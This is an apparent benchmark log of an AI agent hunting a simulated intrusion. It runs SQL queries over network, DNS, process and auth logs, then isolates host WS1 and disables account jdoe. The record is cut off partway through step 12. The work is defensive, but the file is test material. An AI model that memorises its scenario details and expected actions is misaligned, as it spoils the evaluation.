@@ -1,0 +1,305 @@
+{
+ "hunt": "T-P2",
+ "pilot_only": false,
+ "void": false,
+ "tool_events": [],
+ "backend": "agy",
+ "model": "gemini-4-hydrogen-high",
+ "trial": 5,
+ "condition": "evidence",
+ "steps": [
+  {
+   "step": 1,
+   "wall_s": 12.74,
+   "agy_s": 10.870305711,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 12663,
+    "output_tokens": 2364,
+    "thinking_tokens": 2040,
+    "cache_read_tokens": 0,
+    "total_tokens": 15027
+   },
+   "est_prompt_tokens": 446,
+   "est_reply_tokens": 192,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\":\"query\",\"sql\":\"WITH diffs AS (SELECT src_hostname, src_ip, dst_ip, dst_port, protocol_name, time, time - LAG(time) OVER (PARTITION BY src_ip, dst_ip, dst_port ORDER BY time) AS dt_ms FROM network WHERE NOT (dst_ip LIKE '10.%' OR dst_ip LIKE '192.168.%' OR dst_ip LIKE '127.%' OR regexp_matches(dst_ip, '^172\\\\.(1[6-9]|2[0-9]|3[0-1])\\\\.')) ) SELECT MAX(src_hostname) AS src_hostname, src_ip, dst_ip, dst_port, protocol_name, COUNT(*) AS cnt, ROUND(AVG(dt_ms)/1000.0, 2) AS avg_dt_s, ROUND(STDDEV(dt_ms)/1000.0, 2) AS std_dt_s, MIN(dt_ms) AS min_dt_ms, MAX(dt_ms) AS max_dt_ms, MIN(time) AS first_ts, MAX(time) AS last_ts FROM diffs GROUP BY src_ip, dst_ip, dst_port, protocol_name HAVING COUNT(*) \\u003e= 3 ORDER BY std_dt_s ASC NULLS LAST, cnt DESC LIMIT 50\"}\n",
+   "sql": "WITH diffs AS (SELECT src_hostname, src_ip, dst_ip, dst_port, protocol_name, time, time - LAG(time) OVER (PARTITION BY src_ip, dst_ip, dst_port ORDER BY time) AS dt_ms FROM network WHERE NOT (dst_ip LIKE '10.%' OR dst_ip LIKE '192.168.%' OR dst_ip LIKE '127.%' OR regexp_matches(dst_ip, '^172\\.(1[6-9]|2[0-9]|3[0-1])\\.')) ) SELECT MAX(src_hostname) AS src_hostname, src_ip, dst_ip, dst_port, protocol_name, COUNT(*) AS cnt, ROUND(AVG(dt_ms)/1000.0, 2) AS avg_dt_s, ROUND(STDDEV(dt_ms)/1000.0, 2) AS std_dt_s, MIN(dt_ms) AS min_dt_ms, MAX(dt_ms) AS max_dt_ms, MIN(time) AS first_ts, MAX(time) AS last_ts FROM diffs GROUP BY src_ip, dst_ip, dst_port, protocol_name HAVING COUNT(*) >= 3 ORDER BY std_dt_s ASC NULLS LAST, cnt DESC LIMIT 50",
+   "rows": 50
+  },
+  {
+   "step": 2,
+   "wall_s": 17.35,
+   "agy_s": 15.463988251,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 21413,
+    "output_tokens": 3116,
+    "thinking_tokens": 2836,
+    "cache_read_tokens": 18612,
+    "total_tokens": 24529
+   },
+   "est_prompt_tokens": 2260,
+   "est_reply_tokens": 150,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"query\", \"sql\": \"SELECT event_uid, time, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, src_ip, src_hostname, query_hostname, answer FROM dns WHERE answer LIKE '%203.0.113.66%' OR (src_ip = '10.10.1.21' AND time BETWEEN 1767866000000 AND 1767871000000) ORDER BY time ASC LIMIT 50\"}\n{\"action\":\"query\",\"sql\":\"SELECT event_uid, time, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, src_ip, src_hostname, query_hostname, answer FROM dns WHERE answer LIKE '%203.0.113.66%' OR (src_ip = '10.10.1.21' AND time BETWEEN 1767866000000 AND 1767871000000) ORDER BY time ASC LIMIT 50\"}\n",
+   "sql": "SELECT event_uid, time, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, src_ip, src_hostname, query_hostname, answer FROM dns WHERE answer LIKE '%203.0.113.66%' OR (src_ip = '10.10.1.21' AND time BETWEEN 1767866000000 AND 1767871000000) ORDER BY time ASC LIMIT 50",
+   "rows": 18
+  },
+  {
+   "step": 3,
+   "wall_s": 14.45,
+   "agy_s": 12.350006786,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 24396,
+    "output_tokens": 2457,
+    "thinking_tokens": 2183,
+    "cache_read_tokens": 18253,
+    "total_tokens": 26853
+   },
+   "est_prompt_tokens": 2836,
+   "est_reply_tokens": 167,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"query\", \"sql\": \"SELECT event_uid, time, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, device_hostname, actor_user_uid, image_name, cmd_line, parent_image_name, pid FROM process WHERE device_hostname = 'WS1' OR (device_hostname = 'WS21' AND time BETWEEN 1767865000000 AND 1767871000000) ORDER BY time ASC LIMIT 50\"}\n{\"action\":\"query\",\"sql\":\"SELECT event_uid, time, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, device_hostname, actor_user_uid, image_name, cmd_line, parent_image_name, pid FROM process WHERE device_hostname = 'WS1' OR (device_hostname = 'WS21' AND time BETWEEN 1767865000000 AND 1767871000000) ORDER BY time ASC LIMIT 50\"}\n",
+   "sql": "SELECT event_uid, time, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, device_hostname, actor_user_uid, image_name, cmd_line, parent_image_name, pid FROM process WHERE device_hostname = 'WS1' OR (device_hostname = 'WS21' AND time BETWEEN 1767865000000 AND 1767871000000) ORDER BY time ASC LIMIT 50",
+   "rows": 35
+  },
+  {
+   "step": 4,
+   "wall_s": 16.2,
+   "agy_s": 14.190014878,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 27415,
+    "output_tokens": 3160,
+    "thinking_tokens": 2486,
+    "cache_read_tokens": 24699,
+    "total_tokens": 30575
+   },
+   "est_prompt_tokens": 4379,
+   "est_reply_tokens": 407,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"query\", \"sql\": \"SELECT 'asset' AS tbl, hostname AS a, ip AS b, instance_uid AS c, canonical_asset AS d, NULL AS e FROM asset WHERE hostname = 'WS1' OR ip = '10.10.1.21' UNION ALL SELECT 'net_non93', src_hostname, src_ip, dst_ip, CAST(dst_port AS VARCHAR), CAST(COUNT(*) AS VARCHAR) FROM network WHERE NOT (dst_ip LIKE '10.%' OR dst_ip LIKE '192.168.%' OR dst_ip LIKE '127.%' OR regexp_matches(dst_ip, '^172\\\\.(1[6-9]|2[0-9]|3[0-1])\\\\.')) AND dst_ip NOT LIKE '93.184.%' GROUP BY 1,2,3,4,5 UNION ALL SELECT 'dns_non93', src_hostname, src_ip, query_hostname, answer, CAST(COUNT(*) AS VARCHAR) FROM dns WHERE answer NOT LIKE '93.184.%' AND NOT (answer LIKE '10.%' OR answer LIKE '192.168.%' OR answer LIKE '127.%' OR regexp_matches(answer, '^172\\\\.(1[6-9]|2[0-9]|3[0-1])\\\\.')) GROUP BY 1,2,3,4,5 LIMIT 50\"}\n{\"action\":\"query\",\"sql\":\"SELECT 'asset' AS tbl, hostname AS a, ip AS b, instance_uid AS c, canonical_asset AS d, NULL AS e FROM asset WHERE hostname = 'WS1' OR ip = '10.10.1.21' UNION ALL SELECT 'net_non93', src_hostname, src_ip, dst_ip, CAST(dst_port AS VARCHAR), CAST(COUNT(*) AS VARCHAR) FROM network WHERE NOT (dst_ip LIKE '10.%' OR dst_ip LIKE '192.168.%' OR dst_ip LIKE '127.%' OR regexp_matches(dst_ip, '^172\\\\.(1[6-9]|2[0-9]|3[0-1])\\\\.')) AND dst_ip NOT LIKE '93.184.%' GROUP BY 1,2,3,4,5 UNION ALL SELECT 'dns_non93', src_hostname, src_ip, query_hostname, answer, CAST(COUNT(*) AS VARCHAR) FROM dns WHERE answer NOT LIKE '93.184.%' AND NOT (answer LIKE '10.%' OR answer LIKE '",
+   "sql": "SELECT 'asset' AS tbl, hostname AS a, ip AS b, instance_uid AS c, canonical_asset AS d, NULL AS e FROM asset WHERE hostname = 'WS1' OR ip = '10.10.1.21' UNION ALL SELECT 'net_non93', src_hostname, src_ip, dst_ip, CAST(dst_port AS VARCHAR), CAST(COUNT(*) AS VARCHAR) FROM network WHERE NOT (dst_ip LIKE '10.%' OR dst_ip LIKE '192.168.%' OR dst_ip LIKE '127.%' OR regexp_matches(dst_ip, '^172\\.(1[6-9]|2[0-9]|3[0-1])\\.')) AND dst_ip NOT LIKE '93.184.%' GROUP BY 1,2,3,4,5 UNION ALL SELECT 'dns_non93', src_hostname, src_ip, query_hostname, answer, CAST(COUNT(*) AS VARCHAR) FROM dns WHERE answer NOT LIKE '93.184.%' AND NOT (answer LIKE '10.%' OR answer LIKE '192.168.%' OR answer LIKE '127.%' OR regexp_matches(answer, '^172\\.(1[6-9]|2[0-9]|3[0-1])\\.')) GROUP BY 1,2,3,4,5 LIMIT 50",
+   "rows": 3
+  },
+  {
+   "step": 5,
+   "wall_s": 23.82,
+   "agy_s": 21.683041041,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 29115,
+    "output_tokens": 4671,
+    "thinking_tokens": 3621,
+    "cache_read_tokens": 25191,
+    "total_tokens": 33786
+   },
+   "est_prompt_tokens": 4645,
+   "est_reply_tokens": 585,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"query\", \"sql\": \"SELECT 'process' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, device_hostname AS host, actor_user_uid AS usr, cmd_line AS detail1, parent_image_name AS detail2 FROM process WHERE actor_user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR device_hostname = 'WS1' UNION ALL SELECT 'auth', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), target_host, user_uid, src_ip || ' ' || COALESCE(src_country,''), outcome || ' remote=' || CAST(is_remote AS VARCHAR) FROM auth WHERE user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR target_host = 'WS1' UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), src_ip, actor_user_uid, service || ':' || api_operation, COALESCE(resource,'') FROM api WHERE actor_user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR src_ip = '10.10.1.21' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, CAST(start_time AS VARCHAR), CAST(end_time AS VARCHAR) FROM session WHERE user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR host = 'WS1' ORDER BY utc ASC LIMIT 50\"}\n{\"action\":\"query\",\"sql\":\"SELECT 'process' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, device_hostname AS host, actor_user_uid AS usr, cmd_line AS detail1, parent_image_name AS detail2 FROM process WHERE actor_user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR device_hostname = 'WS1' UNION",
+   "sql": "SELECT 'process' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, device_hostname AS host, actor_user_uid AS usr, cmd_line AS detail1, parent_image_name AS detail2 FROM process WHERE actor_user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR device_hostname = 'WS1' UNION ALL SELECT 'auth', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), target_host, user_uid, src_ip || ' ' || COALESCE(src_country,''), outcome || ' remote=' || CAST(is_remote AS VARCHAR) FROM auth WHERE user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR target_host = 'WS1' UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), src_ip, actor_user_uid, service || ':' || api_operation, COALESCE(resource,'') FROM api WHERE actor_user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR src_ip = '10.10.1.21' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, CAST(start_time AS VARCHAR), CAST(end_time AS VARCHAR) FROM session WHERE user_uid = 'S-1-5-21-3623811015-3361044348-30300820-1107' OR host = 'WS1' ORDER BY utc ASC LIMIT 50",
+   "rows": 3
+  },
+  {
+   "step": 6,
+   "wall_s": 21.88,
+   "agy_s": 20.104797738,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 26122,
+    "output_tokens": 5030,
+    "thinking_tokens": 4552,
+    "cache_read_tokens": 0,
+    "total_tokens": 31152
+   },
+   "est_prompt_tokens": 5118,
+   "est_reply_tokens": 339,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\":\"query\",\"sql\":\"SELECT 'auth' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, target_host AS host, user_uid AS usr, src_ip || ' ' || COALESCE(src_country,'') AS d1, outcome || ' succ=' || CAST(is_success AS VARCHAR) || ' rem=' || CAST(is_remote AS VARCHAR) AS d2 FROM auth WHERE user_uid LIKE '%jdoe%' OR target_host = 'WS1' OR user_uid LIKE '%1107%' UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), aws_region, actor_user_uid, service || ':' || api_operation || ' src=' || src_ip, COALESCE(resource,'') || ' mfa=' || COALESCE(CAST(mfa_present AS VARCHAR),'') || ':' || COALESCE(mfa_value,'') FROM api WHERE actor_user_uid LIKE '%jdoe%' OR actor_user_uid LIKE '%1107%' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, strftime(epoch_ms(start_time), '%Y-%m-%dT%H:%M:%SZ'), strftime(epoch_ms(end_time), '%Y-%m-%dT%H:%M:%SZ') FROM session WHERE user_uid LIKE '%jdoe%' OR host = 'WS1' UNION ALL SELECT 'process', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), device_hostname, actor_user_uid, cmd_line, parent_image_name FROM process WHERE actor_user_uid LIKE '%jdoe%' UNION ALL SELECT 'asset', hostname, NULL, canonical_asset, ip, instance_uid, NULL FROM asset WHERE hostname IN ('WS1', 'WS21') ORDER BY utc ASC LIMIT 50\"}\n",
+   "sql": "SELECT 'auth' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, target_host AS host, user_uid AS usr, src_ip || ' ' || COALESCE(src_country,'') AS d1, outcome || ' succ=' || CAST(is_success AS VARCHAR) || ' rem=' || CAST(is_remote AS VARCHAR) AS d2 FROM auth WHERE user_uid LIKE '%jdoe%' OR target_host = 'WS1' OR user_uid LIKE '%1107%' UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), aws_region, actor_user_uid, service || ':' || api_operation || ' src=' || src_ip, COALESCE(resource,'') || ' mfa=' || COALESCE(CAST(mfa_present AS VARCHAR),'') || ':' || COALESCE(mfa_value,'') FROM api WHERE actor_user_uid LIKE '%jdoe%' OR actor_user_uid LIKE '%1107%' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, strftime(epoch_ms(start_time), '%Y-%m-%dT%H:%M:%SZ'), strftime(epoch_ms(end_time), '%Y-%m-%dT%H:%M:%SZ') FROM session WHERE user_uid LIKE '%jdoe%' OR host = 'WS1' UNION ALL SELECT 'process', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), device_hostname, actor_user_uid, cmd_line, parent_image_name FROM process WHERE actor_user_uid LIKE '%jdoe%' UNION ALL SELECT 'asset', hostname, NULL, canonical_asset, ip, instance_uid, NULL FROM asset WHERE hostname IN ('WS1', 'WS21') ORDER BY utc ASC LIMIT 50",
+   "rows": 0
+  },
+  {
+   "step": 7,
+   "wall_s": 17.66,
+   "agy_s": 15.729174744,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 29399,
+    "output_tokens": 3991,
+    "thinking_tokens": 2949,
+    "cache_read_tokens": 26674,
+    "total_tokens": 33390
+   },
+   "est_prompt_tokens": 5516,
+   "est_reply_tokens": 732,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"query\", \"sql\": \"SELECT 'auth' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, target_host AS host, user_uid AS usr, src_ip || ' ' || COALESCE(src_country,'') AS d1, outcome || ' succ=' || CAST(is_success AS VARCHAR) || ' rem=' || CAST(is_remote AS VARCHAR) AS d2 FROM auth WHERE user_uid LIKE '%jdoe%' OR target_host = 'WS1' OR user_uid LIKE '%1107%' UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), aws_region, actor_user_uid, service || ':' || api_operation || ' src=' || src_ip, COALESCE(resource,'') || ' mfa=' || COALESCE(CAST(mfa_present AS VARCHAR),'') || ':' || COALESCE(CAST(mfa_value AS VARCHAR),'') FROM api WHERE actor_user_uid LIKE '%jdoe%' OR actor_user_uid LIKE '%1107%' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, strftime(epoch_ms(start_time), '%Y-%m-%dT%H:%M:%SZ'), strftime(epoch_ms(end_time), '%Y-%m-%dT%H:%M:%SZ') FROM session WHERE user_uid LIKE '%jdoe%' OR host = 'WS1' UNION ALL SELECT 'process', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), device_hostname, actor_user_uid, cmd_line, parent_image_name FROM process WHERE actor_user_uid LIKE '%jdoe%' OR cmd_line LIKE '%203.0.113.66%' OR cmd_line LIKE '%cdn-telemetry%' UNION ALL SELECT 'asset', hostname, NULL, canonical_asset, ip, instance_uid, NULL FROM asset WHERE hostname IN ('WS1', 'WS21') OR ip = '10.10.1.21' ORDER BY utc ASC LIMIT 50\"}\n{\"action\":\"query\",\"sql\":\"SELECT 'au",
+   "sql": "SELECT 'auth' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, target_host AS host, user_uid AS usr, src_ip || ' ' || COALESCE(src_country,'') AS d1, outcome || ' succ=' || CAST(is_success AS VARCHAR) || ' rem=' || CAST(is_remote AS VARCHAR) AS d2 FROM auth WHERE user_uid LIKE '%jdoe%' OR target_host = 'WS1' OR user_uid LIKE '%1107%' UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), aws_region, actor_user_uid, service || ':' || api_operation || ' src=' || src_ip, COALESCE(resource,'') || ' mfa=' || COALESCE(CAST(mfa_present AS VARCHAR),'') || ':' || COALESCE(CAST(mfa_value AS VARCHAR),'') FROM api WHERE actor_user_uid LIKE '%jdoe%' OR actor_user_uid LIKE '%1107%' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, strftime(epoch_ms(start_time), '%Y-%m-%dT%H:%M:%SZ'), strftime(epoch_ms(end_time), '%Y-%m-%dT%H:%M:%SZ') FROM session WHERE user_uid LIKE '%jdoe%' OR host = 'WS1' UNION ALL SELECT 'process', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), device_hostname, actor_user_uid, cmd_line, parent_image_name FROM process WHERE actor_user_uid LIKE '%jdoe%' OR cmd_line LIKE '%203.0.113.66%' OR cmd_line LIKE '%cdn-telemetry%' UNION ALL SELECT 'asset', hostname, NULL, canonical_asset, ip, instance_uid, NULL FROM asset WHERE hostname IN ('WS1', 'WS21') OR ip = '10.10.1.21' ORDER BY utc ASC LIMIT 50",
+   "rows": 50
+  },
+  {
+   "step": 8,
+   "wall_s": 25.62,
+   "agy_s": 23.679155724,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 36019,
+    "output_tokens": 5456,
+    "thinking_tokens": 4306,
+    "cache_read_tokens": 31323,
+    "total_tokens": 41475
+   },
+   "est_prompt_tokens": 7603,
+   "est_reply_tokens": 761,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"query\", \"sql\": \"SELECT 'asset' AS tbl, hostname AS uid, '' AS utc, canonical_asset AS host, ip AS usr, instance_uid AS d1, '' AS d2 FROM asset WHERE hostname IN ('WS1', 'WS21') OR ip = '10.10.1.21' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, strftime(epoch_ms(start_time), '%Y-%m-%dT%H:%M:%SZ'), strftime(epoch_ms(end_time), '%Y-%m-%dT%H:%M:%SZ') FROM session WHERE user_uid LIKE '%jdoe%' OR user_uid LIKE '%1107%' OR host = 'WS1' UNION ALL SELECT 'auth', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), COALESCE(target_host,''), user_uid, src_ip || ' ' || COALESCE(src_country,''), outcome || ' succ=' || CAST(is_success AS VARCHAR) || ' rem=' || CAST(is_remote AS VARCHAR) FROM auth WHERE user_uid LIKE '%jdoe%' OR target_host = 'WS1' OR (user_uid LIKE '%1107%' AND time >= 1767830400000) UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), COALESCE(aws_region,''), actor_user_uid, service || ':' || api_operation || ' src=' || src_ip, COALESCE(resource,'') FROM api WHERE actor_user_uid LIKE '%jdoe%' OR src_ip = '203.0.113.66' OR (actor_user_uid LIKE '%1107%' AND time >= 1767830400000) UNION ALL SELECT 'process', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), device_hostname, actor_user_uid, cmd_line, parent_image_name FROM process WHERE actor_user_uid LIKE '%jdoe%' OR device_hostname = 'WS1' OR (actor_user_uid LIKE '%1107%' AND time >= 1767830400000) ORDER BY tbl,",
+   "sql": "SELECT 'asset' AS tbl, hostname AS uid, '' AS utc, canonical_asset AS host, ip AS usr, instance_uid AS d1, '' AS d2 FROM asset WHERE hostname IN ('WS1', 'WS21') OR ip = '10.10.1.21' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, strftime(epoch_ms(start_time), '%Y-%m-%dT%H:%M:%SZ'), strftime(epoch_ms(end_time), '%Y-%m-%dT%H:%M:%SZ') FROM session WHERE user_uid LIKE '%jdoe%' OR user_uid LIKE '%1107%' OR host = 'WS1' UNION ALL SELECT 'auth', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), COALESCE(target_host,''), user_uid, src_ip || ' ' || COALESCE(src_country,''), outcome || ' succ=' || CAST(is_success AS VARCHAR) || ' rem=' || CAST(is_remote AS VARCHAR) FROM auth WHERE user_uid LIKE '%jdoe%' OR target_host = 'WS1' OR (user_uid LIKE '%1107%' AND time >= 1767830400000) UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), COALESCE(aws_region,''), actor_user_uid, service || ':' || api_operation || ' src=' || src_ip, COALESCE(resource,'') FROM api WHERE actor_user_uid LIKE '%jdoe%' OR src_ip = '203.0.113.66' OR (actor_user_uid LIKE '%1107%' AND time >= 1767830400000) UNION ALL SELECT 'process', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), device_hostname, actor_user_uid, cmd_line, parent_image_name FROM process WHERE actor_user_uid LIKE '%jdoe%' OR device_hostname = 'WS1' OR (actor_user_uid LIKE '%1107%' AND time >= 1767830400000) ORDER BY tbl, utc LIMIT 50",
+   "rows": 50
+  },
+  {
+   "step": 9,
+   "wall_s": 30.75,
+   "agy_s": 29.054022979,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 42840,
+    "output_tokens": 6668,
+    "thinking_tokens": 5500,
+    "cache_read_tokens": 37154,
+    "total_tokens": 49508
+   },
+   "est_prompt_tokens": 10256,
+   "est_reply_tokens": 802,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"query\", \"sql\": \"SELECT 'auth' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, COALESCE(target_host,'') AS host, user_uid AS usr, src_ip || ' ' || COALESCE(src_country,'') AS d1, outcome || ' succ=' || CAST(is_success AS VARCHAR) || ' rem=' || CAST(is_remote AS VARCHAR) AS d2 FROM auth WHERE user_uid LIKE '%jdoe%' OR target_host = 'WS1' OR src_ip LIKE '203.0.113.%' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, strftime(epoch_ms(start_time), '%Y-%m-%dT%H:%M:%SZ'), strftime(epoch_ms(end_time), '%Y-%m-%dT%H:%M:%SZ') FROM session WHERE user_uid LIKE '%jdoe%' OR host = 'WS1' UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), COALESCE(aws_region,''), actor_user_uid, service || ':' || api_operation || ' src=' || src_ip, COALESCE(resource,'') || ' mfa=' || COALESCE(CAST(mfa_present AS VARCHAR),'') || ':' || COALESCE(CAST(mfa_value AS VARCHAR),'') FROM api WHERE (actor_user_uid LIKE '%jdoe%' OR src_ip LIKE '203.0.113.%') AND api_operation != 'GetObject' UNION ALL SELECT 'process', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), device_hostname, actor_user_uid, cmd_line, parent_image_name FROM process WHERE actor_user_uid LIKE '%jdoe%' OR device_hostname = 'WS1' OR cmd_line LIKE '%203.0.113.%' UNION ALL SELECT 'net_203', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), src_hostname, src_ip, dst_ip || ':' || CAST(dst_port AS VARCHAR), protoco",
+   "sql": "SELECT 'auth' AS tbl, event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ') AS utc, COALESCE(target_host,'') AS host, user_uid AS usr, src_ip || ' ' || COALESCE(src_country,'') AS d1, outcome || ' succ=' || CAST(is_success AS VARCHAR) || ' rem=' || CAST(is_remote AS VARCHAR) AS d2 FROM auth WHERE user_uid LIKE '%jdoe%' OR target_host = 'WS1' OR src_ip LIKE '203.0.113.%' UNION ALL SELECT 'session', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), host, user_uid, strftime(epoch_ms(start_time), '%Y-%m-%dT%H:%M:%SZ'), strftime(epoch_ms(end_time), '%Y-%m-%dT%H:%M:%SZ') FROM session WHERE user_uid LIKE '%jdoe%' OR host = 'WS1' UNION ALL SELECT 'api', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), COALESCE(aws_region,''), actor_user_uid, service || ':' || api_operation || ' src=' || src_ip, COALESCE(resource,'') || ' mfa=' || COALESCE(CAST(mfa_present AS VARCHAR),'') || ':' || COALESCE(CAST(mfa_value AS VARCHAR),'') FROM api WHERE (actor_user_uid LIKE '%jdoe%' OR src_ip LIKE '203.0.113.%') AND api_operation != 'GetObject' UNION ALL SELECT 'process', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), device_hostname, actor_user_uid, cmd_line, parent_image_name FROM process WHERE actor_user_uid LIKE '%jdoe%' OR device_hostname = 'WS1' OR cmd_line LIKE '%203.0.113.%' UNION ALL SELECT 'net_203', event_uid, strftime(epoch_ms(time), '%Y-%m-%dT%H:%M:%SZ'), src_hostname, src_ip, dst_ip || ':' || CAST(dst_port AS VARCHAR), protocol_name FROM network WHERE dst_ip LIKE '203.0.113.%' AND src_hostname != 'WS1' ORDER BY utc ASC LIMIT 50",
+   "rows": 7
+  },
+  {
+   "step": 10,
+   "wall_s": 38.83,
+   "agy_s": 36.902145188,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 45883,
+    "output_tokens": 8673,
+    "thinking_tokens": 8631,
+    "cache_read_tokens": 38498,
+    "total_tokens": 54556
+   },
+   "est_prompt_tokens": 10987,
+   "est_reply_tokens": 20,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"isolate_host\", \"host\": \"WS1\"}\n{\"action\":\"isolate_host\",\"host\":\"WS1\"}\n"
+  },
+  {
+   "step": 11,
+   "wall_s": 34.33,
+   "agy_s": 32.303136419,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 44329,
+    "output_tokens": 7471,
+    "thinking_tokens": 7421,
+    "cache_read_tokens": 38528,
+    "total_tokens": 51800
+   },
+   "est_prompt_tokens": 11006,
+   "est_reply_tokens": 29,
+   "tools_used": [],
+   "structured_ok": true,
+   "reply": "{\"action\": \"disable_account\", \"user\": \"jdoe@acme.example\"}\n{\"action\":\"disable_account\",\"user\":\"jdoe@acme.example\"}\n"
+  },
+  {
+   "step": 12,
+   "wall_s": 15.26,
+   "agy_s": 13.188335417,
+   "status": "SUCCESS",
+   "usage": {
+    "input_tokens": 41085,
+    "output_tokens": 2975,
+    "thinking_tokens": 2257,
+    "cache_read_tokens": 38560,
+    "total_tokens": 44060
+   },
+   "est_prompt_tokens": 11029,
+   "est_reply_tokens": 304,
+   "tools_used": [],
+   "structured_ok": true,
